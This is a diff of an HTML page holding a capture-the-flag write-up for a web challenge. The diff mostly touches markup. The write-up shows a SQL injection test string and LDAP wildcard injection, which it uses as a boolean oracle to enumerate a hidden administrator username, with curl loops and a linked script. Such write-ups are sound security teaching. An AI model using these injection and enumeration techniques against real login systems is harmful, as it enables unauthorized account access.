@@ -17,21 +17,10 @@
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
-  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf2">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf2">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf2" defer></script>
   
-  <script>
-    window.MathJax = {
-      tex: {
-        inlineMath: [['\\(', '\\)'], ['$', '$']],
-        displayMath: [['\\[', '\\]'], ['$$', '$$']],
-        processEscapes: true
-      },
-      options: { skipHtmlTags: ['script', 'noscript', 'style', 'textarea', 'pre', 'code'] }
-    };
-  </script>
-  <script defer src="https://cdn.jsdelivr.net/npm/mathjax@3/es5/tex-chtml.js"></script>
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-dapdap">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -81,41 +70,36 @@
 </blockquote>
 <h2 id="1-initial-reconnaissance">1. Initial Reconnaissance</h2>
 <p>I started by requesting the home page and saving its HTML for local inspection:</p>
-<div class="language-bash highlight">
-<span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s1">'http://cdcamxwl32pue3e6m5l3nq94bq36o5l3n1jwfqz6o-web.cybertalentslabs.com'</span>
+<div class="language-bash highlight"><pre><span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s1">'http://cdcamxwl32pue3e6m5l3nq94bq36o5l3n1jwfqz6o-web.cybertalentslabs.com'</span>
 mkdir<span class="w"> </span>-p<span class="w"> </span>~/dapdap
 <span class="nb">cd</span><span class="w"> </span>~/dapdap
 curl<span class="w"> </span>-sS<span class="w"> </span>-D<span class="w"> </span>response-headers.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>index.html
-</code></div>
+</code></pre></div>
 <p>The page returned <strong>HTTP 200 OK</strong>. The response identified the web server as <code>nginx/1.27.1</code>, and the HTML page title was <code>Identifier</code>.</p>
 <p>I inspected the page source:</p>
-<div class="language-bash highlight">
-<span></span><code>grep<span class="w"> </span>-nE<span class="w"> </span><span class="s1">'form|user_id|password|login|admin|secret'</span><span class="w"> </span>index.html
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>grep<span class="w"> </span>-nE<span class="w"> </span><span class="s1">'form|user_id|password|login|admin|secret'</span><span class="w"> </span>index.html
+</code></pre></div>
 <p>The page contained a login form that submitted a <code>POST</code> request to <code>/</code> with these fields:</p>
-<div class="language-html highlight">
-<span></span><code><span class="p">&lt;</span><span class="nt">form</span> <span class="na">action</span><span class="o">=</span><span class="s">"/"</span> <span class="na">method</span><span class="o">=</span><span class="s">"POST"</span><span class="p">&gt;</span>
+<div class="language-html highlight"><pre><span></span><code><span class="p">&lt;</span><span class="nt">form</span> <span class="na">action</span><span class="o">=</span><span class="s">"/"</span> <span class="na">method</span><span class="o">=</span><span class="s">"POST"</span><span class="p">&gt;</span>
   <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"text"</span> <span class="na">name</span><span class="o">=</span><span class="s">"user_id"</span> <span class="p">/&gt;</span>
   <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"password"</span> <span class="na">name</span><span class="o">=</span><span class="s">"password"</span> <span class="p">/&gt;</span>
   <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"hidden"</span> <span class="na">name</span><span class="o">=</span><span class="s">"login"</span> <span class="na">value</span><span class="o">=</span><span class="s">"1"</span> <span class="p">/&gt;</span>
 <span class="p">&lt;/</span><span class="nt">form</span><span class="p">&gt;</span>
-</code></div>
+</code></pre></div>
 <p>A comment near the end of the HTML was especially interesting. It said that the administrator's username had been changed to something secret and difficult to guess. I treated this as the main challenge clue: the username itself was likely important.</p>
 <h2 id="2-checking-common-web-paths">2. Checking Common Web Paths</h2>
 <p>I checked a small set of common page names to see whether the application exposed a separate login, admin, user, or API endpoint:</p>
-<div class="language-bash highlight">
-<span></span><code><span class="k">for</span><span class="w"> </span>path<span class="w"> </span><span class="k">in</span><span class="w"> </span>admin<span class="w"> </span>admin.php<span class="w"> </span>login.php<span class="w"> </span>index.php<span class="w"> </span>users.php<span class="w"> </span>directory.php<span class="w"> </span>api.php<span class="p">;</span><span class="w"> </span><span class="k">do</span>
+<div class="language-bash highlight"><pre><span></span><code><span class="k">for</span><span class="w"> </span>path<span class="w"> </span><span class="k">in</span><span class="w"> </span>admin<span class="w"> </span>admin.php<span class="w"> </span>login.php<span class="w"> </span>index.php<span class="w"> </span>users.php<span class="w"> </span>directory.php<span class="w"> </span>api.php<span class="p">;</span><span class="w"> </span><span class="k">do</span>
 <span class="w">    </span><span class="nb">printf</span><span class="w"> </span><span class="s1">'%-16s '</span><span class="w"> </span><span class="s2">"</span><span class="nv">$path</span><span class="s2">"</span>
 <span class="w">    </span>curl<span class="w"> </span>-sS<span class="w"> </span>-o<span class="w"> </span>/tmp/dapdap-response<span class="w"> </span><span class="se">\</span>
 <span class="w">      </span>-w<span class="w"> </span><span class="s1">'%{http_code} %{size_download}\n'</span><span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/</span><span class="nv">$path</span><span class="s2">"</span>
 <span class="k">done</span>
-</code></div>
+</code></pre></div>
 <p>The paths <code>/admin</code>, <code>/admin.php</code>, <code>/login.php</code>, <code>/users.php</code>, <code>/directory.php</code>, and <code>/api.php</code> returned <strong>404 Not Found</strong>. <code>/index.php</code> returned the same <code>Identifier</code> page as <code>/</code>.</p>
 <p>This suggested that the login logic was handled by the root page rather than by a separate login endpoint.</p>
 <h2 id="3-understanding-the-login-response">3. Understanding the Login Response</h2>
 <p>I first established a session and tested the visible guest credentials:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
 
 curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span>-c<span class="w"> </span>cookies.txt<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
@@ -125,14 +109,12 @@ curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span
 <span class="w">  </span>-o<span class="w"> </span>guest-login.html
 
 grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+'</span><span class="w"> </span>guest-login.html
-</code></div>
+</code></pre></div>
 <p>The response contained:</p>
-<div class="language-text highlight">
-<span></span><code>Welcome guest
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>Welcome guest
+</code></pre></div>
 <p>I then sent an invalid username and password:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>invalid-cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>invalid-cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
 
 curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>invalid-cookies.txt<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
@@ -142,16 +124,14 @@ curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span
 <span class="w">  </span>-o<span class="w"> </span>invalid-login.html
 
 grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+|Credentials are wrong!'</span><span class="w"> </span>invalid-login.html
-</code></div>
+</code></pre></div>
 <p>The response contained:</p>
-<div class="language-text highlight">
-<span></span><code>Credentials are wrong!
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>Credentials are wrong!
+</code></pre></div>
 <p>These tests established a useful response difference: successful authentication produced a <code>Welcome ...</code> message, while rejected credentials produced <code>Credentials are wrong!</code>.</p>
 <h2 id="4-a-sql-injection-check">4. A SQL Injection Check</h2>
 <p>Because the login form accepted user-controlled fields, I briefly checked whether a basic SQL injection string changed the result:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>invalid-cookies.txt<span class="w"> </span><span class="se">\</span>
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>invalid-cookies.txt<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s2">"user_id=' OR '1'='1' -- -"</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'password=wrong'</span><span class="w"> </span><span class="se">\</span>
@@ -159,12 +139,11 @@ grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome
 <span class="w">  </span>-o<span class="w"> </span>sql-test.html
 
 grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+|Credentials are wrong!'</span><span class="w"> </span>sql-test.html
-</code></div>
+</code></pre></div>
 <p>The application returned <code>Credentials are wrong!</code>. The response was a normal HTML page, with no visible SQL or PHP error. This particular SQL-style payload did not bypass the login, so I did not treat SQL injection as the solution.</p>
 <h2 id="5-identifying-ldap-wildcard-behavior">5. Identifying LDAP Wildcard Behavior</h2>
 <p>The challenge's username hint made it important to test how the application handled special characters. I submitted an asterisk in both form fields, using a fresh session:</p>
-<div class="language-bash highlight">
-<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>ldap-cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
+<div class="language-bash highlight"><pre><span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-c<span class="w"> </span>ldap-cookies.txt<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
 
 curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span>ldap-cookies.txt<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
@@ -174,11 +153,10 @@ curl<span class="w"> </span>-sS<span class="w"> </span>-b<span class="w"> </span
 <span class="w">  </span>-o<span class="w"> </span>wildcard-test.html
 
 grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome [^&lt;]+|Credentials are wrong!'</span><span class="w"> </span>wildcard-test.html
-</code></div>
+</code></pre></div>
 <p>The response was:</p>
-<div class="language-text highlight">
-<span></span><code>Welcome *
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>Welcome *
+</code></pre></div>
 <p>This was the important behavior. The asterisk was being treated as a wildcard by the authentication check, consistent with an LDAP filter rather than a normal literal username comparison.</p>
 <p>I could now use the login response as a <strong>boolean oracle</strong>:</p>
 <ul>
@@ -189,8 +167,7 @@ grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome
 <h2 id="6-testing-username-prefixes">6. Testing Username Prefixes</h2>
 <p>I tested several candidate prefixes with <code>password=*</code>. The first batch included <code>admin*</code>, <code>g*</code>, <code>gu*</code>, <code>gue*</code>, and <code>guest*</code>.</p>
 <p>The shell initially expanded unquoted patterns such as <code>a*</code> and <code>g*</code> into local filenames. I corrected this by disabling pathname expansion with <code>set -f</code> and placing each pattern in quotes:</p>
-<div class="language-bash highlight">
-<span></span><code><span class="nb">set</span><span class="w"> </span>-f
+<div class="language-bash highlight"><pre><span></span><code><span class="nb">set</span><span class="w"> </span>-f
 
 <span class="k">for</span><span class="w"> </span>prefix<span class="w"> </span><span class="k">in</span><span class="w"> </span><span class="s1">'a*'</span><span class="w"> </span><span class="s1">'ad*'</span><span class="w"> </span><span class="s1">'adm*'</span><span class="w"> </span><span class="s1">'admin*'</span><span class="w"> </span><span class="s1">'g*'</span><span class="w"> </span><span class="s1">'gu*'</span><span class="w"> </span><span class="s1">'gue*'</span><span class="w"> </span><span class="s1">'guest*'</span><span class="p">;</span><span class="w"> </span><span class="k">do</span>
 <span class="w">    </span><span class="nb">printf</span><span class="w"> </span><span class="s1">'%-10s '</span><span class="w"> </span><span class="s2">"</span><span class="nv">$prefix</span><span class="s2">"</span>
@@ -204,16 +181,15 @@ grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'Welcome
 <span class="k">done</span>
 
 <span class="nb">set</span><span class="w"> </span>+f
-</code></div>
+</code></pre></div>
 <p>The <code>g*</code>, <code>gu*</code>, <code>gue*</code>, and <code>guest*</code> patterns matched the known guest account. The <code>admin*</code> pattern did not match. This prevented me from mistaking the known guest account for the administrator.</p>
 <p>I then tested the first character across lowercase letters, uppercase letters, and digits. The positive results included <code>g*</code>, <code>m*</code>, and <code>x*</code> (and their uppercase equivalents). Since <code>g*</code> was already explained by the guest account, I investigated the <code>x*</code> branch.</p>
 <p>The next prefix tests narrowed the branch as follows:</p>
-<div class="language-text highlight">
-<span></span><code>x*    -&gt; match
+<div class="language-text highlight"><pre><span></span><code>x*    -&gt; match
 xx*   -&gt; match
 xxx*  -&gt; match
 xxxf* -&gt; match
-</code></div>
+</code></pre></div>
 <p>At this point, continuing manually one character at a time would be repetitive. I automated the prefix checks.</p>
 <h2 id="7-automating-prefix-enumeration">7. Automating Prefix Enumeration</h2>
 <p>I used a separate Python script so that the enumeration logic would not be mixed into the write-up. The script is provided as <a href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/Dapdap/ldap_enum.py" target="_blank" rel="noopener noreferrer"><code>ldap_enum.py</code></a>.</p>
@@ -229,15 +205,13 @@ xxxf* -&gt; match
 </ol>
 <h3 id="requirements">Requirements</h3>
 <p>I used Python 3 and the <code>requests</code> package. On Kali or another Debian-based system, I can install the package with:</p>
-<div class="language-bash highlight">
-<span></span><code>sudo<span class="w"> </span>apt<span class="w"> </span>update
+<div class="language-bash highlight"><pre><span></span><code>sudo<span class="w"> </span>apt<span class="w"> </span>update
 sudo<span class="w"> </span>apt<span class="w"> </span>install<span class="w"> </span>python3-requests
-</code></div>
+</code></pre></div>
 <h3 id="running-the-script">Running the script</h3>
 <p>Save <code>ldap_enum.py</code> in the same directory as this Markdown file, review the <code>TARGET</code> value at the top, then run:</p>
-<div class="language-bash highlight">
-<span></span><code>python3<span class="w"> </span>ldap_enum.py
-</code></div>
+<div class="language-bash highlight"><pre><span></span><code>python3<span class="w"> </span>ldap_enum.py
+</code></pre></div>
 <p>During this investigation I started the automated search from the previously confirmed prefix <code>xxxf</code>. The script found further matching extensions and eventually identified a complete username candidate. The exact value is intentionally hidden in the spoiler section below.</p>
 <h3 id="important-implementation-detail">Important implementation detail</h3>
 <p>The script uses <code>requests</code> to send form data, so characters such as <code>{</code>, <code>}</code>, <code>*</code>, and <code>#</code> are URL-encoded correctly. This avoids shell wildcard expansion and reduces mistakes when testing special characters.</p>
@@ -250,18 +224,16 @@ sudo<span class="w"> </span>apt<span class="w"> </span>install<span class="w"> <
 <details>
 <summary><strong>Spoiler — recovered username (click to reveal)</strong></summary>
 
-<div class="language-text highlight">
-<span></span><code>xxxflag{xxxxxx_xxxxxxxxx_xxxx}xxx
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>xxxflag{xxxxxx_xxxxxxxxx_xxxx}xxx
+</code></pre></div>
 
 </details>
 
 <details>
 <summary><strong>Spoiler — extracted flag (click to reveal)</strong></summary>
 
-<div class="language-text highlight">
-<span></span><code>flag{REDACTED}
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>flag{REDACTED}
+</code></pre></div>
 
 </details>
 
